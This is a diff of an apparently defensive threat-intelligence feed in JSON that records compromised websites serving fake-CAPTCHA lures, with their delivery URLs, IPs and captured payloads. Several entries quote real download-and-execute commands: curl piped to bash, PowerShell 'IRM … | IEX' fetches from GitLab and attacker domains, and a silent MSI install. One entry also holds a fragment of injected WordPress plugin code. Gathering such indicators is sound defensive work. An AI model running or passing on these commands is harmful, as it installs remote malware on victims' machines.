@@ -1,5 +1,83 @@
 [
   {
+    "UrlDomain": "steelcraft-nw.org",
+    "DeliveryUrl": [
+      "87o6euix.artoftheseas.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "198.57.151.248"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix[.]artoftheseas[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx52btce01vg0omlm96301nj",
+    "ScannedAt": "2026-12-01T19:01:08.401000+00:00"
+  },
+  {
+    "UrlDomain": "www.zahnarztpraxis-elkhaldi.de",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "82.100.220.61"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx52bosg01ur0oml5vggjshu",
+    "ScannedAt": "2026-12-01T19:01:02.473000+00:00"
+  },
+  {
+    "UrlDomain": "xn--jrgen-gutknecht-zvb.de",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "81.169.145.80"
+    ],
+    "Related": [],
+    "Payload": "Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=...",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx52axzo01u50omlmia7z263",
+    "ScannedAt": "2026-12-01T19:00:27.751000+00:00"
+  },
+  {
+    "UrlDomain": "sundayeatclub.com",
+    "DeliveryUrl": [
+      "cookiedatabase.org"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx528h9p01sz0omlbgs16gna",
+    "ScannedAt": "2026-12-01T18:58:32.749000+00:00"
+  },
+  {
     "UrlDomain": "cultour-mne-kos.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -7428,84 +7506,5 @@
     ],
     "ReportId": "cmwv2awoh0c040nmlb3t1x1r7",
     "ScannedAt": "2026-11-24T19:02:44.216000+00:00"
-  },
-  {
-    "UrlDomain": "eastwoodchurch.com",
-    "DeliveryUrl": [
-      "img-codes-cloude.info",
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/3f5a6d13ba8f4f3d"
-    ],
-    "IP": [
-      "160.153.0.207"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3f5a6d13ba8f4f3d')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/3f5a6d13ba8f4f3d"
-    ],
-    "ReportId": "cmwv1x36l0b8l0nmlxoggkbf7",
-    "ScannedAt": "2026-11-24T18:51:59.509000+00:00"
-  },
-  {
-    "UrlDomain": "save-money-explore-future.netlify.app",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/ki9ao4wpdn/3d32e71b41be6ac2"
-    ],
-    "IP": [
-      "63.176.8.218"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/ki9ao4wpdn/3d32e71b41be6ac2')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/ki9ao4wpdn/3d32e71b41be6ac2"
-    ],
-    "ReportId": "cmwv1s4cm0azn0nmlkv8b9b53",
-    "ScannedAt": "2026-11-24T18:48:07.730000+00:00"
-  },
-  {
-    "UrlDomain": "snocapdrivein.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "192.241.159.152"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads"
-    ],
-    "ReportId": "cmwv1qxno0ayg0nmlh2cufokm",
-    "ScannedAt": "2026-11-24T18:47:12.299000+00:00"
-  },
-  {
-    "UrlDomain": "finomes.com",
-    "DeliveryUrl": [
-      "dakiloifhsnuukka.com",
-      "undatepu.com"
-    ],
-    "PayloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "IP": [
-      "93.127.179.230"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://undatepu.com/x"
-    ],
-    "ReportId": "cmwv1pfr90awr0nmllw1gkrif",
-    "ScannedAt": "2026-11-24T18:46:02.559000+00:00"
   }
 ]
